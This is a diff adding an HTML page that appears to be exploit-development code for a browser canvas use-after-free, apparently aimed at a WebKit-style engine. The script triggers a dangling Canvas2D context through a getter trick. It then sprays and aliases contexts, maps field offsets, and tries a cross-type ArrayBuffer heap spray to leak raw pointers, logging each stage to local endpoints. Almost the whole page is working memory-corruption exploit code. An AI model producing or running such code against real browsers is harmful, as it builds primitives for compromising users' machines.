@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S10X</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function hex64(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+function hexbuf(u8,off,len){var h="";for(var i=off+len-1;i>=off;i--)h+=("0"+u8[i].toString(16)).slice(-2);return "0x"+h;}
+
+function makeUAF(){
+  var c=document.createElement("canvas");c.width=1;c.height=1;
+  var d=null,o={};
+  Object.defineProperty(o,"alpha",{get:function(){d=c.getContext("2d");return true;}});
+  c.getContext("bitmaprenderer",o);
+  return d;
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S10X: Canvas UAF Cross-Type Spray ===");
+
+// Strategy: Canvas UAF frees Canvas2DContext (C++ object, bmalloc).
+// ArrayBuffer backing stores also use bmalloc.
+// If we find the right size, ArrayBuffer data can fill freed Canvas2D memory.
+// Then we read raw bytes (including pointers) through the ArrayBuffer.
+
+// Step 1: Determine Canvas2DContext size via spray oracle
+// Create UAF, spray Canvas2D of same type (known to work), determine size class
+
+L("--- Phase 1: Size oracle via same-type spray ---");
+var d1 = makeUAF();
+if(!d1){L("P1: UAF fail");S("fail");return;}
+L("P1: UAF ok");
+
+// Spray 2000 Canvas2D contexts (same as stage5/6 — this works)
+var canvases = [];
+for(var i=0;i<2000;i++){
+  var cc=document.createElement("canvas");cc.width=1;cc.height=1;
+  cc.getContext("2d");
+  canvases.push(cc);
+}
+L("P1: sprayed 2000 ctx2d");
+
+// Find alias partner
+d1.lineWidth = 7331.7331;
+var aliasIdx = -1;
+for(var i=0;i<canvases.length;i++){
+  var ctx = canvases[i].getContext("2d");
+  if(ctx && ctx.lineWidth > 7331 && ctx.lineWidth < 7332){
+    aliasIdx = i;
+    break;
+  }
+}
+
+if(aliasIdx < 0){
+  L("P1: no alias found in 2000 canvases");
+  S("no alias");
+  // Cleanup
+  canvases = null;
+  L("=== S10X DONE ===");
+  return;
+}
+
+var aliasCtx = canvases[aliasIdx].getContext("2d");
+L("P1: alias at index " + aliasIdx);
+
+// Verify bidirectional
+aliasCtx.lineWidth = 9876.5;
+L("P1: wrote 9876.5 via alias, read via d1: " + d1.lineWidth);
+
+// Read all accessible fields through d1 to map the Canvas2DContext layout
+L("--- Phase 2: Canvas2D state dump ---");
+var xf = d1.getTransform();
+L("P2: transform: a="+hex64(xf.a)+" b="+hex64(xf.b)+" c="+hex64(xf.c)+" d="+hex64(xf.d)+" e="+hex64(xf.e)+" f="+hex64(xf.f));
+L("P2: lineWidth="+hex64(d1.lineWidth));
+L("P2: globalAlpha="+hex64(d1.globalAlpha));
+L("P2: miterLimit="+hex64(d1.miterLimit));
+L("P2: shadowOffsetX="+hex64(d1.shadowOffsetX));
+L("P2: shadowOffsetY="+hex64(d1.shadowOffsetY));
+L("P2: shadowBlur="+hex64(d1.shadowBlur));
+L("P2: lineDashOffset="+hex64(d1.lineDashOffset));
+L("P2: font='"+d1.font+"'");
+L("P2: fillStyle='"+d1.fillStyle+"'");
+L("P2: strokeStyle='"+d1.strokeStyle+"'");
+L("P2: shadowColor='"+d1.shadowColor+"'");
+L("P2: lineCap='"+d1.lineCap+"'");
+L("P2: lineJoin='"+d1.lineJoin+"'");
+L("P2: textAlign='"+d1.textAlign+"'");
+L("P2: textBaseline='"+d1.textBaseline+"'");
+L("P2: direction='"+d1.direction+"'");
+L("P2: imageSmoothingEnabled="+d1.imageSmoothingEnabled);
+try{L("P2: imageSmoothingQuality='"+d1.imageSmoothingQuality+"'");}catch(e){}
+try{L("P2: filter='"+d1.filter+"'");}catch(e){}
+
+// Phase 3: Write known patterns at different field offsets via alias
+// then try to detect which fields alias which internal offsets
+L("--- Phase 3: Field offset mapping ---");
+
+// Write unique doubles through alias, read them back through d1
+// This confirms which fields share the exact same memory
+var testVals = [
+  {name:"lineWidth", write:function(v){aliasCtx.lineWidth=v;}, read:function(){return d1.lineWidth;}},
+  {name:"globalAlpha", write:function(v){aliasCtx.globalAlpha=v;}, read:function(){return d1.globalAlpha;}},
+  {name:"miterLimit", write:function(v){aliasCtx.miterLimit=v;}, read:function(){return d1.miterLimit;}},
+  {name:"shadowOffsetX", write:function(v){aliasCtx.shadowOffsetX=v;}, read:function(){return d1.shadowOffsetX;}},
+  {name:"shadowOffsetY", write:function(v){aliasCtx.shadowOffsetY=v;}, read:function(){return d1.shadowOffsetY;}},
+  {name:"shadowBlur", write:function(v){aliasCtx.shadowBlur=v;}, read:function(){return d1.shadowBlur;}},
+  {name:"lineDashOffset", write:function(v){aliasCtx.lineDashOffset=v;}, read:function(){return d1.lineDashOffset;}}
+];
+
+for(var i=0;i<testVals.length;i++){
+  var tv = testVals[i];
+  var magic = 100.100 + i * 111.111;
+  tv.write(magic);
+  var rd = tv.read();
+  var match = (Math.abs(rd - magic) < 0.001);
+  L("P3: "+tv.name+": wrote "+magic+" read "+rd+" match="+match);
+}
+
+// Phase 4: Transform matrix — 6 consecutive doubles
+// Write via alias setTransform, read via d1 getTransform
+L("--- Phase 4: Transform matrix alias ---");
+aliasCtx.setTransform(11.11, 22.22, 33.33, 44.44, 55.55, 66.66);
+var xf2 = d1.getTransform();
+L("P4: a="+xf2.a+" b="+xf2.b+" c="+xf2.c+" d="+xf2.d+" e="+xf2.e+" f="+xf2.f);
+
+// Phase 5: Cross-type spray attempt
+// Free 100 of the sprayed canvases, then allocate ArrayBuffers
+L("--- Phase 5: Cross-type spray ---");
+
+// Save the alias canvas - don't touch it
+var aliasCvs = canvases[aliasIdx];
+
+// Free many contexts by nulling references
+// (The contexts of removed canvases should be GC'd)
+var freedCount = 0;
+for(var i=0;i<canvases.length;i++){
+  if(i === aliasIdx) continue;
+  canvases[i] = null;
+  freedCount++;
+}
+L("P5: nulled "+freedCount+" canvas refs");
+
+// GC pressure
+for(var i=0;i<1000;i++) new ArrayBuffer(2048);
+L("P5: GC pressure done");
+
+// Now try to spray ArrayBuffers into freed Canvas2D memory
+// Try different sizes around estimated Canvas2DContext size
+var sizes = [128, 192, 256, 320, 384, 448, 512, 640, 768, 1024];
+
+for(var si=0;si<sizes.length;si++){
+  var sz = sizes[si];
+  var abs = [];
+  for(var j=0;j<100;j++){
+    var ab = new ArrayBuffer(sz);
+    var u8 = new Uint8Array(ab);
+    // Fill with size-specific pattern
+    for(var k=0;k<sz;k++) u8[k] = (si+1) & 0xFF;
+    abs.push(ab);
+  }
+
+  // Check if alias still works (if memory was reclaimed, alias would crash/change)
+  try {
+    var lw = aliasCtx.lineWidth;
+    // If lw changed from what we set, something overwrote the memory
+    // We set lineWidth to 100.100 + 0*111.111 = 100.100 in Phase 3
+    if(Math.abs(lw - 100.100) > 0.001 && lw !== 0 && !isNaN(lw)){
+      L("P5: sz="+sz+" lineWidth CHANGED to "+lw+" ("+hex64(lw)+") *** OVERLAP? ***");
+
+      // Scan ArrayBuffers for non-pattern bytes
+      for(var j=0;j<abs.length;j++){
+        var u8 = new Uint8Array(abs[j]);
+        var diff = false;
+        for(var k=0;k<sz;k++){
+          if(u8[k] !== ((si+1)&0xFF)){diff=true;break;}
+        }
+        if(diff){
+          L("P5: AB["+j+"] sz="+sz+" has non-pattern bytes at offset "+k);
+          for(var k2=0;k2<Math.min(sz,128);k2+=8){
+            L("P5: +0x"+k2.toString(16)+": "+hexbuf(u8,k2,8));
+          }
+          break;
+        }
+      }
+    }
+  } catch(e) {
+    L("P5: sz="+sz+" ERROR reading alias: "+e.message+" *** CRASH = OVERLAP! ***");
+  }
+  abs = null;
+}
+
+// Phase 6: Check if d1 (original dangling) still accessible
+L("--- Phase 6: dangling d1 check ---");
+try {
+  var lw6 = d1.lineWidth;
+  L("P6: d1.lineWidth = "+lw6+" ("+hex64(lw6)+")");
+} catch(e) {
+  L("P6: d1 access ERROR: "+e.message);
+}
+
+S("done");
+L("=== S10X DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s10x"}');}catch(e){}
+}
+</script>
+</body>
+</html>
